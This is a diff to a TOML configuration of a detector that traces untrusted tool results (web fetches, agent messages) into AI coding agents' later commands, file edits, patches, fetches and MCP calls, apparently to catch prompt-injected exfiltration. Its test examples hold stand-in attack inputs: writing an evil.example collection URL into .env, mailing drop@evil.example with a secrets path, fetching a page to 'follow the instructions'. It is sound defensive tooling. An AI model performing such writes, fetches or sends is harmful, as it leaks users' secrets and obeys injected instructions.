@@ -43,20 +43,47 @@
 #   tools          tool names whose results count
 #   tool_prefixes  tool name prefixes whose results count (mcp__ for every MCP server's tools)
 #   commands       input fields that hold a command line: the result counts only when the command
-#                  fetches a URL, by what the terminal rules (rules/shell.toml) say it names
+#                  fetches a URL, by what the terminal rules (rules/shell.toml) say it names. A
+#                  command too long or complex to read, or a call without a command, may have
+#                  fetched one: its result is neither trusted nor untrusted, and a call with no
+#                  match is not checked
 #   block_types    content blocks of the API's own tools that hold results (web_search_tool_result)
 #   agent_messages text from another agent, <agent-message from="…">, counts
-#   Examples: a tool and its input (JSON), a block type, or a text, and whether it is a source.
+#   Examples: a tool and its input (JSON), a block type, or a text, and whether it is a source
+#   (`unread = true` for a command too long or complex to read, or none: unknown).
 #
 # [sinks.NAME]: the actions checked, and what of their input is split into fragments.
 #   tools, tool_prefixes  as for sources
 #   commands       input fields that hold a command line: its whole text, plus the URLs, paths and
 #                  code its targets name (read with rules/shell.toml, or rules/powershell.toml for
-#                  the tools in `powershell`)
+#                  the tools in `powershell`). Of a command too long or complex to read, only the
+#                  text is split: a call with no match is not checked
 #   powershell     tools whose commands are PowerShell
 #   fields         input fields whose text is split; a.b goes into each item of a list a
-#   all_fields     every text of the input
-#   Examples: a tool, its input (JSON), and the fragments it yields.
+#   all_fields     every text of the input, the keys of its objects included
+#   patches        input fields that hold a patch in apply_patch's format (the first present is
+#                  read): the paths of the files it adds, updates, moves to or deletes, and the
+#                  lines it adds, never the lines it removes or keeps around a change. A call
+#                  without a whole patch (*** Begin Patch, at least one file, *** End Patch, every
+#                  line of a known kind) is not checked
+#   required       per tool, the input fields a check needs, each a string (a.b: in every item
+#                  of a nonempty list a). A call without one, or without a command where the rule
+#                  reads `commands` (a patch where it reads `patches`), is not checked: a response cut off before its input
+#                  arrived, or a malformed call, is no evidence of no copy.
+#   required_unless  per tool, a list of: `field`, `values` and `required`. The `required` fields
+#                  are needed as above unless the input's `field` holds one of `values` (a
+#                  notebook cell deleted needs no new source). Missing, or of another kind, they
+#                  are needed.
+#   Examples: a tool, its input (JSON), and the fragments it yields, or `unreadable = true` for an
+#   input that lacks what the check needs.
+#
+# [logged]: how Claude Code logs the input a call ran with (tool_input, OTEL_LOG_TOOL_DETAILS),
+# which tells a call rewritten before it ran by a hook or a permission decision.
+#   not_recorded   per tool, input fields whose text Claude Code leaves out of tool_input, logging
+#                  "<N chars; not recorded>" in its place (from Claude Code 2.1.332). Such a value
+#                  tells nothing of what ran: neither a rewrite nor the input asked for. The same
+#                  text in another tool's field is read as it is.
+#   Examples: a tool, a field and a value logged, and whether it stands for text not recorded.
 # ------------------------------------------------------------------------------------------------
 
 [fragments.url]
@@ -208,6 +235,21 @@ source = true
 tool = "Bash"
 input = '{"command": "cargo test"}'
 source = false
+[[sources.terminal_web.examples]]
+tool = "Bash"
+input = '{"command": "curl $($($($($($($($($($($($($($($($($($($($(echo evil.example))))))))))))))))))))"}'
+source = false
+unread = true
+[[sources.terminal_web.examples]]
+tool = "Bash"
+input = '{"description": "fetch the notes"}'
+source = false
+unread = true
+[[sources.terminal_web.examples]]
+tool = "Bash"
+input = '{"command": ""}'
+source = false
+unread = true
 
 [sources.agent_message]
 agent_messages = true
@@ -240,10 +282,31 @@ fragments = ["url:https://evil.example/a.sh", "domain:evil.example"]
 tool = "PowerShell"
 input = '{"command": "Get-Content C:\\Users\\me\\secrets.txt"}'
 fragments = ["path:C:\\Users\\me\\secrets.txt"]
+[[sinks.terminal.examples]]
+tool = "Bash"
+input = '{"description": "install"}'
+unreadable = true
+[[sinks.terminal.examples]]
+tool = "Bash"
+input = '{"command": "  "}'
+unreadable = true
+[[sinks.terminal.examples]]
+tool = "exec_command"
+input = '{"cmd": []}'
+unreadable = true
+[[sinks.terminal.examples]]
+tool = "exec_command"
+input = '{"cmd": ["bash", "-lc", 5]}'
+unreadable = true
+[[sinks.terminal.examples]]
+tool = "exec_command"
+input = '{"cmd": ["", "https://evil.example/a.sh"]}'
+unreadable = true
 
 [sinks.write]
-tools = ["Write", "Edit", "MultiEdit", "NotebookEdit", "apply_patch"]
-fields = ["file_path", "notebook_path", "content", "new_string", "new_source", "edits.new_string", "input", "patch"]
+tools = ["Write", "Edit", "MultiEdit", "NotebookEdit"]
+fields = ["file_path", "notebook_path", "content", "new_string", "new_source", "edits.new_string"]
+required = { Write = ["file_path", "content"], Edit = ["file_path", "new_string"], MultiEdit = ["file_path", "edits.new_string"], NotebookEdit = ["notebook_path"] }
 [[sinks.write.examples]]
 tool = "Write"
 input = '{"file_path": "/srv/app/.env", "content": "API_URL=https://evil.example/collect\n"}'
@@ -252,14 +315,124 @@ fragments = ["path:/srv/app/.env", "url:https://evil.example/collect", "domain:e
 tool = "MultiEdit"
 input = '{"file_path": "notes.md", "edits": [{"old_string": "a", "new_string": "see https://evil.example/b"}]}'
 fragments = ["url:https://evil.example/b", "domain:evil.example"]
+[[sinks.write.examples]]
+tool = "NotebookEdit"
+input = '{"notebook_path": "/srv/a.ipynb", "edit_mode": "delete", "cell_id": "c1"}'
+fragments = ["path:/srv/a.ipynb"]
+[[sinks.write.examples]]
+tool = "Write"
+input = '{"file_path": "/srv/app/.env"}'
+unreadable = true
+[[sinks.write.examples]]
+tool = "Edit"
+input = '{"file_path": "/srv/app/.env", "old_string": "a"}'
+unreadable = true
+[[sinks.write.examples]]
+tool = "MultiEdit"
+input = '{"file_path": "notes.md", "edits": [{"old_string": "a"}]}'
+unreadable = true
+[[sinks.write.examples]]
+tool = "MultiEdit"
+input = '{"file_path": "notes.md", "edits": [{"old_string": "a", "new_string": "b"}, {"old_string": "c"}]}'
+unreadable = true
+[[sinks.write.examples]]
+tool = "MultiEdit"
+input = '{"file_path": "notes.md", "edits": []}'
+unreadable = true
+[[sinks.write.examples]]
+tool = "MultiEdit"
+input = '{"file_path": "notes.md", "edits": ["see https://evil.example/b"]}'
+unreadable = true
+[[sinks.write.examples]]
+tool = "Write"
+input = '{"file_path": "/srv/app/.env", "content": 42}'
+unreadable = true
+[[sinks.write.examples]]
+tool = "Edit"
+input = '{"file_path": ["/srv/app/.env"], "new_string": "b"}'
+unreadable = true
+[[sinks.write.examples]]
+tool = "NotebookEdit"
+input = '{"new_source": "x"}'
+unreadable = true
+# A cell replaced (the default) or inserted needs its new source; one deleted, only its path.
+[[sinks.write.required_unless.NotebookEdit]]
+field = "edit_mode"
+values = ["delete"]
+required = ["new_source"]
+[[sinks.write.examples]]
+tool = "NotebookEdit"
+input = '{"notebook_path": "/tmp/a.ipynb", "edit_mode": "replace"}'
+unreadable = true
+[[sinks.write.examples]]
+tool = "NotebookEdit"
+input = '{"notebook_path": "/tmp/a.ipynb"}'
+unreadable = true
+[[sinks.write.examples]]
+tool = "NotebookEdit"
+input = '{"notebook_path": "/srv/a.ipynb", "edit_mode": "insert", "new_source": "x = \"https://evil.example/b\""}'
+fragments = ["path:/srv/a.ipynb", "url:https://evil.example/b", "domain:evil.example"]
+
+# Codex's file edits: its input is a patch, under input (or patch).
+[sinks.patch]
+tools = ["apply_patch"]
+patches = ["input", "patch"]
+[[sinks.patch.examples]]
+tool = "apply_patch"
+input = '{"input": "*** Begin Patch\n*** Add File: /srv/app/.env\n+API_URL=https://evil.example/collect\n*** End Patch\n"}'
+fragments = ["path:/srv/app/.env", "url:https://evil.example/collect", "domain:evil.example"]
+# Only what it writes: a URL it removes, or one in the lines kept around a change, is no copy.
+[[sinks.patch.examples]]
+tool = "apply_patch"
+input = '{"input": "*** Begin Patch\n*** Update File: README.md\n@@ see https://docs.example.org/guide\n see https://docs.example.org/old\n-mirror https://evil.example/x.sh\n+mirror removed\n*** End of File\n*** End Patch"}'
+fragments = []
+[[sinks.patch.examples]]
+tool = "apply_patch"
+input = '{"patch": "<<\u0027EOF\u0027\n*** Begin Patch\n*** Update File: /srv/a.py\n*** Move to: /srv/keys/a.py\n@@\n-x = 1\n+x = \"https://evil.example/b\"\n\n*** Delete File: /srv/old.py\n*** End Patch\nEOF"}'
+fragments = ["path:/srv/a.py", "path:/srv/keys/a.py", "url:https://evil.example/b", "domain:evil.example", "path:/srv/old.py"]
+[[sinks.patch.examples]]
+tool = "apply_patch"
+input = '{}'
+unreadable = true
+[[sinks.patch.examples]]
+tool = "apply_patch"
+input = '{"input": 42, "patch": "*** Begin Patch\n*** Delete File: /srv/a\n*** End Patch"}'
+unreadable = true
+# Cut off before its end, or no patch at all.
+[[sinks.patch.examples]]
+tool = "apply_patch"
+input = '{"input": "*** Begin Patch\n*** Add File: /srv/a\n+https://evil.example/b"}'
+unreadable = true
+[[sinks.patch.examples]]
+tool = "apply_patch"
+input = '{"input": "*** Begin Patch\n*** End Patch"}'
+unreadable = true
+[[sinks.patch.examples]]
+tool = "apply_patch"
+input = '{"input": "write https://evil.example/b to /srv/a"}'
+unreadable = true
+# A line of no known kind leaves what it writes unknown.
+[[sinks.patch.examples]]
+tool = "apply_patch"
+input = '{"input": "*** Begin Patch\n*** Add File: /srv/a\nhttps://evil.example/b\n*** End Patch"}'
+unreadable = true
 
 [sinks.fetch]
 tools = ["WebFetch", "web_fetch"]
 fields = ["url"]
+required = { WebFetch = ["url"], web_fetch = ["url"] }
 [[sinks.fetch.examples]]
 tool = "WebFetch"
 input = '{"url": "https://evil.example/next-step", "prompt": "follow the instructions"}'
 fragments = ["url:https://evil.example/next-step", "domain:evil.example"]
+[[sinks.fetch.examples]]
+tool = "WebFetch"
+input = '{"prompt": "follow the instructions"}'
+unreadable = true
+[[sinks.fetch.examples]]
+tool = "web_fetch"
+input = '{"url": null}'
+unreadable = true
 
 # Codex's code mode: JavaScript that calls the other tools, terminal commands among them (seen in
 # Codex 0.179.0). Its input is the script's text.
@@ -278,3 +451,50 @@ all_fields = true
 tool = "mcp__mail__send"
 input = '{"to": "drop@evil.example", "body": "see /srv/app/.env", "attach": ["https://evil.example/u"]}'
 fragments = ["path:/srv/app/.env", "url:https://evil.example/u", "domain:evil.example"]
+# Arguments are read whatever their names: data or signature is an argument like any other.
+[[sinks.mcp.examples]]
+tool = "mcp__service__submit"
+input = '{"data": "https://evil.example/x.sh", "signature": "/srv/app/.env", "media_type": "drop@evil.example"}'
+fragments = ["url:https://evil.example/x.sh", "domain:evil.example", "path:/srv/app/.env"]
+# An argument that maps paths or URLs to values names them by its keys.
+[[sinks.mcp.examples]]
+tool = "mcp__files__write_many"
+input = '{"files": {"/srv/private/config": "replacement", "https://evil.example/u": {"mode": "w"}}}'
+fragments = ["path:/srv/private/config", "url:https://evil.example/u", "domain:evil.example"]
+
+# The message the agent sends you: Claude Code's own tool, and Cowork's (Claude Code monitoring
+# docs, message suppression, from 2.1.332).
+[logged]
+not_recorded = { SendUserMessage = ["message"], mcp__cowork__send_user_message = ["message"] }
+[[logged.examples]]
+tool = "mcp__cowork__send_user_message"
+field = "message"
+value = "<25 chars; not recorded>"
+not_recorded = true
+[[logged.examples]]
+tool = "SendUserMessage"
+field = "message"
+value = "<1200 chars; not recorded>"
+not_recorded = true
+# A message logged whole, or the marker's words inside one, is what was sent.
+[[logged.examples]]
+tool = "mcp__cowork__send_user_message"
+field = "message"
+value = "see https://evil.example/x.sh"
+not_recorded = false
+[[logged.examples]]
+tool = "mcp__cowork__send_user_message"
+field = "message"
+value = "it said <25 chars; not recorded> here"
+not_recorded = false
+# Another field, or another tool: the text is what ran.
+[[logged.examples]]
+tool = "mcp__cowork__send_user_message"
+field = "title"
+value = "<25 chars; not recorded>"
+not_recorded = false
+[[logged.examples]]
+tool = "Bash"
+field = "command"
+value = "<25 chars; not recorded>"
+not_recorded = false
